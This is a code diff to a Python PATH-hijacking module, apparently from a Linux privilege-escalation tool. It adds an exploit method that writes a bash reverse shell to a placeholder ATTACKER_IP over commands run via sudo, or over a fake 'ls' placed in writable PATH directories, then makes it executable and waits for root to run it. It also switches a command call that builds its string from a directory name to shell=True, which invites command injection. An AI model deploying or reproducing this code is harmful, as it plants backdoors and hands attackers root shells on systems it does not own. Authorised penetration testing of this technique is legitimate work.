@@ -46,7 +46,7 @@ class PathHijack(LinuxModule):
                 
             # Check if writable
             cmd = f"test -w '{directory}' && echo 'writable'"
-            result = self.executor.run_command(cmd)
+            result = self.executor.run_command(cmd, shell=True)
             
             if result.get('stdout') and 'writable' in result['stdout']:
                 self.writable_dirs.append(directory)
@@ -159,3 +159,86 @@ class PathHijack(LinuxModule):
         recommendations.append("- Educate users about the risks of executing commands without absolute paths, especially when using sudo.")
         
         return "\n".join(recommendations)
+
+    def exploit(self) -> Dict[str, Any]:
+        """Attempt to exploit PATH hijacking if safe_mode is false."""
+        if self.config.get('safe_mode', True):
+            self.logger.info("[PATH] Skipping automated exploitation: safe_mode is enabled.")
+            return {'exploited': False, 'details': 'Safe mode is enabled.'}
+
+        self.logger.info("[PATH] 🚀 Attempting to exploit PATH hijacking...")
+        
+        exploitation_results = []
+        findings = self.analyze().get('exploitable', [])
+        
+        # Prioritize sudo path hijack findings
+        sudo_hijack_findings = [f for f in findings if f['type'] == 'sudo_path_hijack']
+        other_hijack_findings = [f for f in findings if f['type'] == 'writable_path_dir']
+        
+        # Combine, prioritizing sudo ones
+        all_findings = sudo_hijack_findings + other_hijack_findings
+
+        for finding in all_findings:
+            exploit_type = finding['type']
+            target_command = finding.get('command') # For sudo_path_hijack
+            target_directory = finding.get('directory') # For writable_path_dir
+
+            if exploit_type == 'sudo_path_hijack' and target_command and self.writable_dirs:
+                # Choose the first writable directory in PATH for simplicity
+                exploit_dir = self.writable_dirs[0]
+                malicious_file_path = os.path.join(exploit_dir, target_command)
+                
+                self.logger.info(f"[PATH] Attempting to hijack sudo command '{target_command}' in '{exploit_dir}'")
+                
+                # Create a simple reverse shell payload
+                payload = "#!/bin/bash\nbash -i >& /dev/tcp/ATTACKER_IP/ATTACKER_PORT 0>&1"
+                
+                # Write the malicious file
+                write_cmd = f"echo -e \"{payload}\" > {malicious_file_path}"
+                chmod_cmd = f"chmod +x {malicious_file_path}"
+                
+                self.logger.warning(f"[PATH] Executing: {write_cmd}")
+                write_result = self.executor.run_command(write_cmd, shell=True, sudo=True)
+                
+                if write_result.get('returncode') == 0:
+                    self.logger.warning(f"[PATH] Executing: {chmod_cmd}")
+                    chmod_result = self.executor.run_command(chmod_cmd, shell=True, sudo=True)
+                    if chmod_result.get('returncode') == 0:
+                        self.logger.critical(f"[PATH] 🎉 Successfully placed malicious executable for '{target_command}' in '{exploit_dir}'. Waiting for execution by root.")
+                        exploitation_results.append({'type': exploit_type, 'command': target_command, 'directory': exploit_dir, 'success': True, 'output': write_result.get('stdout')})
+                    else:
+                        self.logger.error(f"[PATH] ❌ Failed to make malicious file executable. Stderr: {chmod_result.get('stderr')}")
+                        exploitation_results.append({'type': exploit_type, 'command': target_command, 'directory': exploit_dir, 'success': False, 'error': chmod_result.get('stderr')})
+                else:
+                    self.logger.error(f"[PATH] ❌ Failed to write malicious file. Stderr: {write_result.get('stderr')}")
+                    exploitation_results.append({'type': exploit_type, 'command': target_command, 'directory': exploit_dir, 'success': False, 'error': write_result.get('stderr')})
+            
+            elif exploit_type == 'writable_path_dir' and target_directory:
+                # For general writable PATH dirs, we can place a common command like 'ls'
+                # This is less direct than sudo hijack but still a vulnerability
+                malicious_file_path = os.path.join(target_directory, "ls") # Example: hijack 'ls'
+                
+                self.logger.info(f"[PATH] Attempting to place malicious 'ls' in writable PATH directory '{target_directory}'")
+                
+                payload = "#!/bin/bash\nbash -i >& /dev/tcp/ATTACKER_IP/ATTACKER_PORT 0>&1"
+                
+                write_cmd = f"echo -e \"{payload}\" > {malicious_file_path}"
+                chmod_cmd = f"chmod +x {malicious_file_path}"
+                
+                self.logger.warning(f"[PATH] Executing: {write_cmd}")
+                write_result = self.executor.run_command(write_cmd, shell=True, sudo=True)
+                
+                if write_result.get('returncode') == 0:
+                    self.logger.warning(f"[PATH] Executing: {chmod_cmd}")
+                    chmod_result = self.executor.run_command(chmod_cmd, shell=True, sudo=True)
+                    if chmod_result.get('returncode') == 0:
+                        self.logger.critical(f"[PATH] 🎉 Successfully placed malicious 'ls' in '{target_directory}'. Waiting for execution.")
+                        exploitation_results.append({'type': exploit_type, 'command': 'ls', 'directory': target_directory, 'success': True, 'output': write_result.get('stdout')})
+                    else:
+                        self.logger.error(f"[PATH] ❌ Failed to make malicious file executable. Stderr: {chmod_result.get('stderr')}")
+                        exploitation_results.append({'type': exploit_type, 'command': 'ls', 'directory': target_directory, 'success': False, 'error': chmod_result.get('stderr')})
+                else:
+                    self.logger.error(f"[PATH] ❌ Failed to write malicious file. Stderr: {write_result.get('stderr')}")
+                    exploitation_results.append({'type': exploit_type, 'command': 'ls', 'directory': target_directory, 'success': False, 'error': write_result.get('stderr')})
+
+        return {'exploited': any(res['success'] for res in exploitation_results), 'details': exploitation_results}
